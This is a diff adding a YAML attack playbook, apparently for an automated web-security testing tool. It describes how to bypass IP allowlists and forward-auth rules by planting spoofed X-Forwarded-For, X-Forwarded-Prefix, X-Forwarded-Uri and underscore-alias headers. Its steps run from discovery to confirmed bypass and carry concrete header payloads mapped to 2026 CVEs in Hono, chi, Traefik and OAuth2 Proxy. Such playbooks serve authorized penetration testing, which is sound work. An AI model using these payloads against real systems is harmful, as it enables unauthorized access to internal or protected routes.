@@ -1,0 +1,155 @@
+schema_version: "1.1.0"
+id: forwarded-header-trust-chain
+title: "Forwarded-header trust chain: plant the entry the app trusts (X-Forwarded-For hop, X-Forwarded-Prefix, X-Forwarded-Uri)"
+summary: >
+  Proxies APPEND to X-Forwarded-For and pass most other X-Forwarded-* headers through, so
+  the client controls everything to the left of the last trusted hop and any forwarded header
+  the proxy doesn't rebuild. Access decisions go wrong when the component reading the chain
+  picks the wrong entry (the leftmost, or the wrong count from the right), or when a
+  forward-auth service or auth proxy decides on a header it thinks the proxy set
+  (X-Forwarded-Prefix, X-Forwarded-Uri) but the client sent. 2026 advisories hit Hono's AWS
+  Lambda adapter behind ALB, chi's RealIP middleware, Traefik ForwardAuth and OAuth2 Proxy.
+  The first step is to learn which entry the app trusts, not to guess a spoofed header.
+category: web-appsec
+tags: [x-forwarded-for, forwarded-headers, ip-allowlist, forward-auth, reverse-proxy, access-control, hono, chi, traefik, oauth2-proxy]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when access depends on where a request seems to come from or what a proxy says it
+    was: routes refused as internal-only, office-only or by IP, path-based skip-auth rules in
+    an auth proxy, or a forward-auth service behind a gateway. The app runs behind at least
+    one proxy or load balancer.
+  required_signals:
+    - access_control.function_level.trusts_proxy_header
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: gated_route
+    type: string
+    description: A route refused for network or path reasons, e.g. /internal/config or /admin behind an auth proxy.
+  - name: trusted_position
+    type: string
+    description: Which X-Forwarded-For entry the app uses (leftmost, rightmost, or the Nth from the right), or "socket" if it ignores the header.
+  - name: spoofed_request
+    type: string
+    description: The header set that reached the gated route.
+
+workflow_start: ip-gated-resource
+steps:
+  - id: ip-gated-resource
+    intent: >
+      Find a resource gated by network position or by a path the proxy reports: a 403 that
+      says internal, office, VPN, allowlist or "Forbidden" with no login prompt, an auth
+      proxy's sign-in redirect on some paths but not others (skip-auth routes such as
+      /health, /public, /static), or a gateway with forward-auth. Read the index or docs
+      first; note which routes are open and which are gated.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/   (and /docs, /openapi.json): the route list"
+      - "GET {{TARGET_URL}}/internal/config   expect: 403 with no login prompt = gated by network"
+    captures:
+      - name: gated_route
+        from: derived
+    pivots:
+      on_completion: [which-hop-is-trusted]
+
+  - id: which-hop-is-trusted
+    intent: >
+      Learn which X-Forwarded-For entry the app trusts BEFORE spoofing. Find anything that
+      reflects the client address: a status, whoami, session or debug endpoint, error bodies,
+      rate-limit or audit headers. Send it once with no header and once with a marker
+      (X-Forwarded-For: 198.51.100.7). If the marker comes back, the app takes the leftmost
+      entry (client-controlled). If your real address comes back, it counts from the right or
+      ignores the header. With no reflection, go straight to spoof-trusted-entry and use the
+      gated route's 403/200 as the signal.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/api/status                                   (baseline: your address as the app sees it)"
+      - "GET {{TARGET_URL}}/api/status   X-Forwarded-For: 198.51.100.7   (marker reflected = leftmost entry trusted)"
+      - "GET {{TARGET_URL}}/api/status   X-Forwarded-For: 198.51.100.7, 198.51.100.8   (which of the two comes back?)"
+    captures:
+      - name: trusted_position
+        from: derived
+    pivots:
+      on_completion: [spoof-trusted-entry]
+
+  - id: spoof-trusted-entry
+    intent: >
+      Place an allowed value exactly where the trusted component reads it, on the gated
+      route. Use a private address the allowlist plausibly contains (10.0.0.5, 127.0.0.1,
+      192.168.1.10, 172.16.0.5); for path-based rules, a path the rule lets through. Send each
+      form on its own and compare with the plain request.
+    impact: noisy
+    consumes: [gated_route, trusted_position]
+    payloads:
+      - "Leftmost trusted (the proxy appends the real IP after yours): X-Forwarded-For: 10.0.0.5   (hono aws-lambda behind ALB >= 4.12.0 < 4.12.2 CVE-2026-27700; chi RealIP v5 < 5.3.0 GHSA-3fxj-6jh8-hvhx, GHSA-9g5q-2w5x-hmxf, GHSA-rjr7-jggh-pgcp)"
+      - "Counted from the right with more proxies than the app expects: X-Forwarded-For: 10.0.0.5, 10.0.0.5   (pad until your value lands at the position the app reads)"
+      - "Two X-Forwarded-For header lines: some readers take the first line, proxies append to the last"
+      - "Forward-auth decides on X-Forwarded-Prefix: X-Forwarded-Prefix: /public (a prefix the auth service allows) on the gated route   (Traefik ForwardAuth with trustForwardHeader=false, v2 < 2.11.43, v3 < 3.6.14, CVE-2026-35051)"
+      - "Auth proxy decides skip-auth on X-Forwarded-Uri: GET /admin with X-Forwarded-Uri: /health (a skip-auth route)   (OAuth2 Proxy --reverse-proxy with skip_auth_routes or skip-auth-regex, >= 7.5.0 < 7.15.2, CVE-2026-40575)"
+      - "Underscore alias the gateway doesn't sanitize: X_Forwarded_Proto: https, X_Forwarded_Host: <trusted host>   (Traefik ForwardAuth, v2 < 2.11.43, v3 < 3.6.14, CVE-2026-39858; works when the auth backend treats _ and - alike)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the gated content, where the same request without the header (or with a public address) is refused"
+        confidence: high
+        note: >
+          A 403 for every form means the trusted component reads the socket address or a hop
+          you can't reach: stop. X-Real-IP and True-Client-IP spoofing are the basic case;
+          try them only after the chain forms, since a proxy that sets them overwrites yours.
+    captures:
+      - name: spoofed_request
+        from: derived
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Confirm the bypass: the spoofed request returns the gated content, and the same request
+      without the header, or with a public address in the same position, is still refused.
+      Repeat once.
+    impact: read_only
+    consumes: [spoofed_request]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "gated content only with the planted entry"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a client-planted forwarded-header entry was trusted for an access decision.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the trusted component uses the socket address or a proxy-rebuilt value, or
+      the gate is not network- or path-based (it checks a session or role).
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/forwarded-header-trust-chain.lab.mjs
+  date: "2026-12-08"
+  source: "https://github.com/advisories/GHSA-xh87-mx6m-69f3"
+
+references:
+  - "https://github.com/advisories/GHSA-xh87-mx6m-69f3 (hono aws-lambda getConnInfo behind ALB, CVE-2026-27700, 2026-02-25)"
+  - "https://github.com/advisories/GHSA-3fxj-6jh8-hvhx (chi middleware.RealIP, 2026-06-25)"
+  - "https://github.com/advisories/GHSA-9g5q-2w5x-hmxf (chi RealIP X-Forwarded-For, 2026-06-25)"
+  - "https://github.com/advisories/GHSA-rjr7-jggh-pgcp (chi RealIP, 2026-06-25)"
+  - "https://github.com/advisories/GHSA-6384-m2mw-rf54 (Traefik ForwardAuth X-Forwarded-Prefix, CVE-2026-35051, 2026-04-24)"
+  - "https://github.com/advisories/GHSA-5m6w-wvh7-57vm (Traefik forwarded alias spoofing, CVE-2026-39858, 2026-04-24)"
+  - "https://github.com/advisories/GHSA-7x63-xv5r-3p2x (OAuth2 Proxy X-Forwarded-Uri, CVE-2026-40575, 2026-04-15)"
+  - "CWE-290 (Authentication Bypass by Spoofing), CWE-348 (Use of Less Trusted Source), CWE-345"
